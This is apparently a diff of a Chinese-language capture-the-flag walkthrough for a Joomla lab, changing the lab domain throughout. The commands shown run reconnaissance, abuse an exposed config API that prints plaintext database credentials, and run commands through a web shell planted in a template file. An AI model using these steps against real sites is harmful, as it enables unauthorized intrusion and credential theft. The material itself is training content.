@@ -26,16 +26,16 @@ $ nmap -sC -sV -p80 <TARGET>
 
 ~~~bash
 $ curl -sS http://<TARGET>/contact.html | grep -Eo '[[:alnum:]._%+-]+@[[:alnum:].-]+'
-hello@devvortex.test
+hello@devvortex.ttp
 ~~~
 
 联系邮箱给出了公司使用的域名。先在攻击沙箱中将公开站点映射到目标 IP，并验证解析结果：
 
 ~~~bash
-$ printf '%s %s\n' '<TARGET_IP>' 'devvortex.test' | sudo tee -a /etc/hosts
-<TARGET_IP> devvortex.test
-$ getent hosts devvortex.test
-<TARGET_IP> devvortex.test
+$ printf '%s %s\n' '<TARGET_IP>' 'devvortex.ttp' | sudo tee -a /etc/hosts
+<TARGET_IP> devvortex.ttp
+$ getent hosts devvortex.ttp
+<TARGET_IP> devvortex.ttp
 ~~~
 
 这里的域名来自公开业务页面，而不是题目预先提供的网络配置。它只是侦察线索；仍需通过 HTTP Host 请求确认目标是否承载其他虚拟主机。
@@ -51,7 +51,7 @@ $ getent hosts devvortex.test
 使用公开网站作为固定请求入口，枚举可能的虚拟主机名称：
 
 ~~~bash
-$ ffuf -ac -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -u http://devvortex.test/ -H 'Host: FUZZ.devvortex.test'
+$ ffuf -ac -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -u http://devvortex.ttp/ -H 'Host: fuzz.devvortex.ttp'
 ~~~
 
 `-u` 指定固定的目标 URL，`-H` 让 ffuf 在每次请求中替换 Host 请求头里的 `FUZZ`。当某个值匹配到另一个虚拟主机时，页面内容、响应长度或状态通常会与默认站点不同；`-ac` 可以帮助过滤统一的默认响应。
@@ -59,7 +59,7 @@ $ ffuf -ac -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt 
 发现候选名称后，使用目标 IP 和显式 Host 请求头确认：
 
 ~~~bash
-$ curl -i -H 'Host: dev.devvortex.test' http://<TARGET>/
+$ curl -i -H 'Host: dev.devvortex.ttp' http://<TARGET>/
 ~~~
 
 响应来自 Joomla 站点，而不是公开的企业展示页面。这说明两个站点共用 HTTP 服务，但由不同的虚拟主机配置提供内容。
@@ -67,7 +67,7 @@ $ curl -i -H 'Host: dev.devvortex.test' http://<TARGET>/
 如果使用浏览器直接访问新发现的主机名，需要在攻击沙箱的 hosts 文件中补充该名称：
 
 ~~~bash
-$ printf '%s %s\n' '<TARGET_IP>' 'dev.devvortex.test' | sudo tee -a /etc/hosts
+$ printf '%s %s\n' '<TARGET_IP>' 'dev.devvortex.ttp' | sudo tee -a /etc/hosts
 ~~~
 
 如果使用 curl、Burp 或其他代理直接连接目标 IP，则可以继续通过 Host 请求头选择站点，不必添加隐藏站点名称。
@@ -77,7 +77,7 @@ $ printf '%s %s\n' '<TARGET_IP>' 'dev.devvortex.test' | sudo tee -a /etc/hosts
 读取 Joomla 站点的 robots.txt：
 
 ~~~bash
-$ curl -sS -H 'Host: dev.devvortex.test' http://<TARGET>/robots.txt | grep -E '^(User-agent:|Disallow: /(administrator|api)/)'
+$ curl -sS -H 'Host: dev.devvortex.ttp' http://<TARGET>/robots.txt | grep -E '^(User-agent:|Disallow: /(administrator|api)/)'
 User-agent: *
 Disallow: /administrator/
 Disallow: /api/
@@ -92,7 +92,7 @@ Joomla 的标准 robots.txt 会列出不希望搜索引擎抓取的系统目录�
 检查 Joomla 对外提供的版本清单：
 
 ~~~bash
-$ curl -sS -H 'Host: dev.devvortex.test' http://<TARGET>/administrator/manifests/files/joomla.xml
+$ curl -sS -H 'Host: dev.devvortex.ttp' http://<TARGET>/administrator/manifests/files/joomla.xml
 ~~~
 
 响应中的版本字段为：
@@ -120,7 +120,7 @@ Accept: application/vnd.api+json
 检查应用配置接口：
 
 ~~~bash
-$ curl -sS -H 'Host: dev.devvortex.test' -H 'Accept: application/vnd.api+json' 'http://<TARGET>/api/index.php/v1/config/application?public=true' | jq -r '.. | objects | to_entries[]? | select(.key == "user" or .key == "password" or .key == "db" or .key == "host") | "\(.key)=\(.value)"'
+$ curl -sS -H 'Host: dev.devvortex.ttp' -H 'Accept: application/vnd.api+json' 'http://<TARGET>/api/index.php/v1/config/application?public=true' | jq -r '.. | objects | to_entries[]? | select(.key == "user" or .key == "password" or .key == "db" or .key == "host") | "\(.key)=\(.value)"'
 user=lewis
 password=P4ntherg0t1n5r3c0n##
 db=joomla
@@ -220,7 +220,7 @@ P4ntherg0t1n5r3c0n##
 访问 Joomla 管理入口：
 
 ~~~text
-http://dev.devvortex.test/administrator/
+http://dev.devvortex.ttp/administrator/
 ~~~
 
 使用以下凭据登录：
@@ -268,7 +268,7 @@ defined('_JEXEC') or die;
 保存后，直接请求该模板文件并验证执行身份：
 
 ~~~bash
-$ curl -sS -H 'Host: dev.devvortex.test' 'http://<TARGET>/templates/cassiopeia/error.php?cmd=id%20-un'
+$ curl -sS -H 'Host: dev.devvortex.ttp' 'http://<TARGET>/templates/cassiopeia/error.php?cmd=id%20-un'
 www-data
 ~~~
 
@@ -281,7 +281,7 @@ www-data
 确认执行身份后，通过同一个 PHP 文件读取 Web 服务账户目录中的 Flag：
 
 ~~~bash
-$ curl -sS -H 'Host: dev.devvortex.test' 'http://<TARGET>/templates/cassiopeia/error.php?cmd=cat%20/home/www-data/user.txt'
+$ curl -sS -H 'Host: dev.devvortex.ttp' 'http://<TARGET>/templates/cassiopeia/error.php?cmd=cat%20/home/www-data/user.txt'
 TTP{...}
 ~~~
 
